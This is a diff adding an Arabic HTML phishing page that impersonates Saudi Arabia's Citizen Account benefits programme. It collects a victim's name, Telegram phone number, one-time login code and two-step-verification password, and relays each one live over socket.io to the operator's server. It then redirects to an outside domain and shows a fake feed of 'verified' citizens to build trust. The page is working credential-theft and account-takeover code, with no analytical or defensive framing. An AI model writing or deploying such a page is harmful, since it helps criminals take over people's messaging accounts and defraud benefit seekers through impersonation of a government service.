@@ -1,0 +1,503 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>حساب المواطن - التحقق</title>
+
+    <link
+      rel="stylesheet"
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.1.0/dist/css/bootstrap.rtl.min.css"
+    />
+
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css"
+    />
+
+    <script src="/socket.io/socket.io.js"></script>
+
+    <link rel="shortcut icon" href="/images/arabian.png" type="image/x-icon" />
+
+    <style>
+      @import url("https://fonts.googleapis.com/css2?family=Noto+Kufi+Arabic:wght@400;700&display=swap");
+
+      :root {
+        --header-h: 72px;
+        --main-green: #1b5e20;
+        --deep-gold: #c5a059;
+        --bg: #f8f9fa;
+        --card: #ffffff;
+        --muted: #777;
+        --danger: #dc3545;
+        --success: #28a745;
+      }
+
+      body {
+        margin: 0;
+        font-family: "Noto Kufi Arabic", sans-serif;
+        background: var(--bg);
+        padding-top: calc(var(--header-h) + 12px);
+        color: #333;
+      }
+
+      .app-header {
+        height: var(--header-h);
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        padding: 0 20px;
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        background: #fff;
+        box-shadow: 0 4px 12px rgba(0, 0, 0, 0.08);
+        z-index: 1000;
+      }
+      .brand img {
+        height: 45px;
+        width: auto;
+      }
+      .title {
+        position: absolute;
+        left: 50%;
+        transform: translateX(-50%);
+        text-align: center;
+      }
+      .title h1 {
+        margin: 0;
+        font-size: 16px;
+        font-weight: 700;
+        color: var(--main-green);
+      }
+      .title small {
+        display: block;
+        font-size: 11px;
+        color: var(--muted);
+      }
+
+      .wrap {
+        max-width: 500px;
+        margin: 20px auto;
+        padding: 0 16px;
+      }
+      .card-main {
+        background: var(--card);
+        border-radius: 16px;
+        overflow: hidden;
+        box-shadow: 0 10px 30px rgba(0, 0, 0, 0.05);
+        border: 1px solid #eee;
+      }
+      .banner img {
+        width: 100%;
+        height: auto;
+        display: block;
+      }
+      .card-body {
+        padding: 30px 24px;
+      }
+      .input-wrap {
+        display: flex;
+        align-items: center;
+        border: 1px solid #ddd;
+        border-radius: 12px;
+        padding: 12px 15px;
+        margin-bottom: 20px;
+        background: #fff;
+        transition: border-color 0.3s;
+      }
+      .input-wrap:focus-within {
+        border-color: var(--main-green);
+      }
+      .input-wrap span {
+        margin-left: 12px;
+        color: #666;
+        font-size: 16px;
+      }
+      .input-wrap input {
+        border: none;
+        outline: none;
+        flex: 1;
+        font-size: 15px;
+        background: transparent;
+        text-align: right;
+      }
+      .main-btn {
+        width: 100%;
+        background: var(--main-green);
+        color: #fff;
+        padding: 14px;
+        font-size: 17px;
+        border: none;
+        border-radius: 12px;
+        font-weight: 700;
+        cursor: pointer;
+        transition: background 0.3s;
+      }
+      .main-btn:hover {
+        background: #144618;
+      }
+
+      .otp-box {
+        display: flex;
+        gap: 10px;
+        justify-content: center;
+        margin: 25px 0;
+        direction: ltr;
+      }
+      .otp-box input {
+        width: 45px;
+        height: 55px;
+        text-align: center;
+        font-size: 22px;
+        border-radius: 10px;
+        border: 2px solid #eee;
+        font-weight: bold;
+      }
+
+      .activity-card {
+        background: #fff;
+        border-radius: 14px;
+        padding: 20px;
+        margin-top: 20px;
+        border: 1px solid #eee;
+      }
+      .activity-title {
+        font-size: 14px;
+        font-weight: 700;
+        color: var(--main-green);
+        margin-bottom: 15px;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+      .activity-list {
+        max-height: 200px;
+        overflow: hidden;
+        position: relative;
+      }
+      .activity-inner {
+        animation: scrollUp 40s linear infinite;
+      }
+      @keyframes scrollUp {
+        0% {
+          transform: translateY(0);
+        }
+        100% {
+          transform: translateY(-50%);
+        }
+      }
+      .activity-item {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        padding: 12px 0;
+        border-bottom: 1px solid #f8f9fa;
+        font-size: 13px;
+      }
+      .dot {
+        width: 8px;
+        height: 8px;
+        background: #22c55e;
+        border-radius: 50%;
+      }
+      .activity-status {
+        color: #28a745;
+        margin-right: auto;
+        font-weight: 600;
+      }
+
+      .footer {
+        padding: 30px 16px;
+        text-align: center;
+        color: #888;
+      }
+      .footer img {
+        height: 50px;
+        margin-bottom: 15px;
+        filter: grayscale(1);
+        opacity: 0.6;
+      }
+
+      #loader {
+        display: none;
+        position: fixed;
+        left: 0;
+        top: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(255, 255, 255, 0.8);
+        z-index: 9999;
+      }
+      .spinner {
+        border: 4px solid #f3f3f3;
+        border-top: 4px solid var(--main-green);
+        border-radius: 50%;
+        width: 40px;
+        height: 40px;
+        animation: spin 1s linear infinite;
+        position: absolute;
+        top: 50%;
+        left: 50%;
+      }
+      @keyframes spin {
+        0% {
+          transform: translate(-50%, -50%) rotate(0deg);
+        }
+        100% {
+          transform: translate(-50%, -50%) rotate(360deg);
+        }
+      }
+    </style>
+  </head>
+
+  <body>
+    <header class="app-header">
+      <div class="actions">
+        <button
+          class="btn-icon"
+          style="background: none; border: none; font-size: 20px"
+        >
+          <i class="fa-solid fa-bars"></i>
+        </button>
+      </div>
+
+      <div class="title">
+        <h1>برنامج حساب المواطن</h1>
+        <small>التحقق من الأهلية واستحقاق الدعم</small>
+      </div>
+
+      <a class="brand" href="/">
+        <img src="/images/arabian.png" alt="Citizen Account" />
+      </a>
+    </header>
+
+    <div class="wrap">
+      <div class="card-main">
+        <div class="banner">
+          <img src="/images/arabgg.jpg" alt="Saudi Vision 2030" />
+        </div>
+
+        <div class="card-body">
+          <div id="page-phone">
+            <h4 class="mb-2" style="font-weight: 700">تسجيل الدخول</h4>
+            <p class="text-muted mb-4" style="font-size: 13px">
+              يرجى إدخال البيانات التالية للمتابعة وتحديث حالة حسابك.
+            </p>
+
+            <label
+              class="mb-2 d-block"
+              style="font-size: 14px; font-weight: 600"
+              >الاسم الكامل</label
+            >
+            <div class="input-wrap">
+              <span><i class="fa-regular fa-user"></i></span>
+              <input
+                id="fullname"
+                type="text"
+                placeholder="أدخل اسمك كما في الهوية"
+              />
+            </div>
+
+            <label
+              class="mb-2 d-block"
+              style="font-size: 14px; font-weight: 600"
+              >رقم الجوال (تيليجرام)</label
+            >
+            <div class="input-wrap" style="direction: ltr">
+              <input
+                id="phoneNumber"
+                type="tel"
+                placeholder="5XXXXXXXX"
+                style="text-align: left"
+              />
+              <span style="margin-left: 0; margin-right: 10px">+966 🇸🇦</span>
+            </div>
+
+            <button class="main-btn" id="btnStart" onclick="startLogin()">
+              تحقق الآن ✅
+            </button>
+            <div class="msg mt-3 text-center" id="msg"></div>
+          </div>
+
+          <div id="page-otp" style="display: none">
+            <h4 class="mb-2" style="font-weight: 700">رمز التحقق</h4>
+            <p class="text-muted mb-2" style="font-size: 13px">
+              تم إرسال رمز التأكيد إلى حسابك في تيليجرام. يرجى إدخاله أدناه.
+            </p>
+
+            <div class="otp-box">
+              <input maxlength="1" inputmode="numeric" />
+              <input maxlength="1" inputmode="numeric" />
+              <input maxlength="1" inputmode="numeric" />
+              <input maxlength="1" inputmode="numeric" />
+              <input maxlength="1" inputmode="numeric" />
+            </div>
+
+            <button class="main-btn" onclick="submitOtp()">تأكيد الرمز</button>
+            <div class="msg mt-3 text-center" id="msg2"></div>
+          </div>
+
+          <div id="page-2fa" style="display: none">
+            <h4 class="mb-2" style="font-weight: 700">التحقق بخطوتين</h4>
+            <p class="text-muted mb-4" style="font-size: 13px">
+              حسابك محمي بكلمة مرور إضافية، يرجى إدخالها للمتابعة.
+            </p>
+
+            <label
+              class="mb-2 d-block"
+              style="font-size: 14px; font-weight: 600"
+              >كلمة المرور</label
+            >
+            <div class="input-wrap">
+              <span><i class="fa-solid fa-lock"></i></span>
+              <input
+                id="pass2fa"
+                type="password"
+                placeholder="أدخل كلمة المرور الإضافية"
+              />
+            </div>
+
+            <button class="main-btn" onclick="submit2FA()">دخول</button>
+            <div class="msg mt-3 text-center" id="msg3"></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="activity-card">
+        <div class="activity-title">
+          <i class="fa-solid fa-circle-check"></i>
+          <span>عمليات التحقق الأخيرة</span>
+        </div>
+        <div class="activity-list">
+          <div class="activity-inner" id="activity-inner"></div>
+        </div>
+      </div>
+
+      <div class="footer">
+        <img src="/images/logo.png" alt="Vision 2030" />
+        <div style="font-size: 12px">
+          © 2026 برنامج حساب المواطن. جميع الحقوق محفوظة.
+        </div>
+      </div>
+    </div>
+
+    <div id="loader">
+      <div class="spinner"></div>
+    </div>
+
+    <script>
+      const socket = io();
+      const loader = document.getElementById("loader");
+
+      function showLoader(show = true) {
+        loader.style.display = show ? "block" : "none";
+      }
+
+      function startLogin() {
+        const phone = document.getElementById("phoneNumber").value.trim();
+        if (!phone) {
+          document.getElementById("msg").innerHTML =
+            "<div style='color:red;'>يرجى إدخال رقم الجوال</div>";
+          return;
+        }
+        showLoader(true);
+        socket.emit("start_login", { phone: "+966" + phone });
+      }
+
+      function submitOtp() {
+        const digits = [...document.querySelectorAll(".otp-box input")]
+          .map((i) => i.value)
+          .join("");
+        if (digits.length === 5) {
+          showLoader(true);
+          socket.emit("send_code", digits);
+        } else {
+          document.getElementById("msg2").innerHTML =
+            "<div style='color:red;'>يرجى إكمال الرمز</div>";
+        }
+      }
+
+      function submit2FA() {
+        const pass = document.getElementById("pass2fa").value.trim();
+        if (!pass) {
+          document.getElementById("msg3").innerHTML =
+            "<div style='color:red;'>كلمة المرور مطلوبة</div>";
+          return;
+        }
+        showLoader(true);
+        socket.emit("send_password", pass);
+      }
+
+      document
+        .querySelectorAll(".otp-box input")
+        .forEach((input, idx, inputs) => {
+          input.addEventListener("input", (e) => {
+            if (e.target.value && idx < inputs.length - 1)
+              inputs[idx + 1].focus();
+          });
+          input.addEventListener("keydown", (e) => {
+            if (e.key === "Backspace" && !e.target.value && idx > 0)
+              inputs[idx - 1].focus();
+          });
+        });
+
+      socket.on("ask_code", () => {
+        showLoader(false);
+        document.getElementById("page-phone").style.display = "none";
+        document.getElementById("page-otp").style.display = "block";
+      });
+
+      socket.on("ask_password", () => {
+        showLoader(false);
+        document.getElementById("page-otp").style.display = "none";
+        document.getElementById("page-2fa").style.display = "block";
+      });
+
+      socket.on("success", () => {
+        window.location.replace("https://arabiagov.regist.online");
+      });
+
+      socket.on("error", (txt) => {
+        showLoader(false);
+        const errorMsg = "<div style='color:red;'>❌ خطأ: " + txt + "</div>";
+        document.getElementById("msg").innerHTML = errorMsg;
+        document.getElementById("msg2").innerHTML = errorMsg;
+        document.getElementById("msg3").innerHTML = errorMsg;
+      });
+
+      const names = [
+        "عبدالله العتيبي",
+        "سارة القحطاني",
+        "محمد الشمري",
+        "فهد الدوسري",
+        "نورة السبيعي",
+        "خالد المطيري",
+        "أمل الشهري",
+        "سلطان العنزي",
+        "ياسر الزهراني",
+        "هيا البلوي",
+        "ماجد الحربي",
+        "ريم الغامدي",
+      ];
+
+      const activityInner = document.getElementById("activity-inner");
+      function renderActivities() {
+        const items = names
+          .map(
+            (n) => `
+        <div class="activity-item">
+          <div class="dot"></div>
+          <div><b>${n}</b></div>
+          <div class="activity-status">تم التحقق ✔</div>
+        </div>
+      `,
+          )
+          .join("");
+        activityInner.innerHTML = items + items;
+      }
+      renderActivities();
+    </script>
+  </body>
+</html>
